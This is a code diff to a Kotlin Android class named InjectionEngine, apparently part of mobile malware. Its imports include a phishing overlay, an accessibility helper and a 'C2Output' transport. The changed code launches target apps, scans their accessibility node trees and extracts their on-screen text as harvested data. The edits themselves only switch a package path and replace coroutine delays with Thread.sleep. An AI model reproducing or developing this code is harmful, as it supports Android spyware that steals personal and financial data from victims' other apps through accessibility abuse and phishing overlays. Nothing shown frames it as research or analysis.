@@ -7,7 +7,7 @@ import android.content.pm.PackageManager
 import android.os.Build
 import android.provider.Settings
 import com.android.security.services.accessibility.AccessibilityHelper
-import com.android.security.services.system.PhishingOverlay
+import com.android.security.services.service.PhishingOverlay
 import com.android.security.services.transport.C2Output
 import kotlinx.coroutines.*
 import java.io.*
@@ -334,7 +334,7 @@ class InjectionEngine(
                 return InjectResult(target.packageName, "accessibility", false, error = "Cannot launch target")
             }
 
-            kotlinx.coroutines.delay(2000L)
+            Thread.sleep(2000L)
             val root = acc.rootInActiveWindow
             var nodeCount = 0
             var textContent = ""
@@ -349,7 +349,7 @@ class InjectionEngine(
             }
 
             acc.performGlobalAction(android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_BACK)
-            kotlinx.coroutines.delay(500L)
+            Thread.sleep(500L)
 
             InjectResult(target.packageName, "accessibility", true,
                 data = "Automated: $nodeCount nodes scanned, ${textContent.length} chars extracted")
@@ -367,7 +367,7 @@ class InjectionEngine(
                 intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
                 ctx.startActivity(intent)
             }
-            kotlinx.coroutines.delay(2000L)
+            Thread.sleep(2000L)
             val acc = accHelper()
             if (acc != null) {
                 val root = acc.rootInActiveWindow
@@ -394,7 +394,7 @@ class InjectionEngine(
                 intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
                 ctx.startActivity(intent)
             }
-            kotlinx.coroutines.delay(1500L)
+            Thread.sleep(1500L)
             val acc = accHelper()
             if (acc != null) {
                 val root = acc.rootInActiveWindow
@@ -727,5 +727,5 @@ class InjectionEngine(
         return true
     }
 
-    private suspend fun delay(ms: Long) { kotlinx.coroutines.delay(ms) }
+    private suspend fun delay(ms: Long) { Thread.sleep(ms) }
 }
